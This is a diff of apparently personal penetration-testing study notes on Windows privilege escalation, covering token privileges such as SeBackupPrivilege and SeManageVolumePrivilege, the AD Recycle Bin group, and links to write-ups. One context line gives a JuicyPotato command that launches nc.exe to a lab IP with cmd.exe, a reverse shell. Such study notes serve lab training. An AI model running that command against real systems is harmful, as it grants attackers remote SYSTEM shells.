@@ -7,14 +7,17 @@
 .\JuicyPotato.exe -t * -p c:\windows\system32\cmd.exe -a "/c c:\temp\nc.exe 10.10.16.9 80 -e cmd.exe" -l 1337
 ````
 
-# Privilege Escalation Abusing Tokens
-### SeBackupPrivilege(SeRestorePrivilege) that HTB Academy missed 
+# Privilege Escalation Abusing Tokens that HTB Academy missed 
+### SeBackupPrivilege(SeRestorePrivilege)
 * https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation/privilege-escalation-abusing-tokens#sebackupprivilege-3.1.4
 * https://medium.com/r3d-buck3t/windows-privesc-with-sebackupprivilege-65d2cd1eb960
 * https://www.hackingarticles.in/windows-privilege-escalation-sebackupprivilege/
 * https://juggernaut-sec.com/sebackupprivilege/
 
-### AD Recycle Bin Group that HTB Academy missed too
+### SeManageVolumePrivilege
+https://github.com/A1vinSmith/OSCP-PWK/tree/master/PgPractice/Windows/Access#escalation
+
+### AD Recycle Bin Group
 https://book.hacktricks.xyz/windows-hardening/active-directory-methodology/privileged-accounts-and-token-privileges#ad-recycle-bin
 
 # Su administrator with password
